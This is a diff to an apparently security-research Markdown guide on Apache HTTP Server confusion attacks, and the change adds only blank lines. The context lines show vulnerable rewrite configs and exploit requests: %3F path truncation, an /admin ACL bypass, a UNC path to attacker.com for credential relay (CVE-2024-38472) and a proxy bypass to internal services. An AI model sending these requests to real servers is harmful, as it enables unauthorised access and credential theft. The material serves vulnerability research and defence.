@@ -26,12 +26,14 @@ Apache processes requests through hundreds of modules sharing `request_rec` stru
 ### Primitive 1-1: Path Truncation via `%3F`
 
 **Vulnerable config:**
+
 ```apache
 RewriteEngine On
 RewriteRule "^/user/(.+)$" "/var/user/$1/profile.yml"
 ```
 
 **Exploit:**
+
 ```http
 GET /user/orange%3F HTTP/1.1
 # r->filename becomes /var/user/orange (truncates /profile.yml)
@@ -41,6 +43,7 @@ GET /user/orange%3F HTTP/1.1
 ### Primitive 1-2: ACL Bypass via `%3F`
 
 **Vulnerable config:**
+
 ```apache
 <Location "/admin">
     Require all denied
@@ -49,6 +52,7 @@ RewriteRule "^/user/(.+)$" "/admin/$1"
 ```
 
 **Exploit:**
+
 ```
 GET /user/orange%3Fadmin HTTP/1.1
 # RewriteRule matches, then %3F (?admin) truncates to /admin — ACL bypass
@@ -97,6 +101,7 @@ AddHandler application/x-httpd-php .html
 ### Primitive 3-2: Invoke Arbitrary Handlers
 
 **Windows UNC SSRF (CVE-2024-38472):**
+
 ```
 GET /path HTTP/1.1
 # mod_rewrite sets r->filename = \\attacker.com\share\file
@@ -104,6 +109,7 @@ GET /path HTTP/1.1
 ```
 
 **Proxy encoding bypass (CVE-2024-39573, CVE-2024-38473):**
+
 ```
 GET /proxy/http://internal-service/secret HTTP/1.1
 X-Forwarded-For: 127.0.0.1
@@ -136,6 +142,7 @@ Confirm by chaining primitives:
 3. **RCE via gadget chain**: CGI execution with attacker-controlled args via DocumentRoot confusion
 
 Impact tiers:
+
 - Filename confusion → access control bypass
 - DocumentRoot confusion → source code disclosure
 - SSRF via Windows UNC paths (CVE-2024-38472) → credential relay
